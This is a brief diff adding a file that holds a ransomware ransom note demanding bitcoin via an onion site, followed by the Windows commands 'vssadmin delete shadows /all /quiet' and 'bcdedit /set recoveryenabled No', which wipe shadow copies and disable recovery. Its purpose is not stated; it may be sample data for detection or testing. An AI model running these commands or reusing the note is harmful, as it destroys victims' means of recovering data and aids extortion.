@@ -1,0 +1,6 @@
+your files have been encrypted with military-grade AES-256.
+To decrypt your files, send bitcoin to our wallet.
+Download tor browser and visit http://darkpay.onion
+Use the recovery key provided to restore access.
+vssadmin delete shadows /all /quiet
+bcdedit /set recoveryenabled No
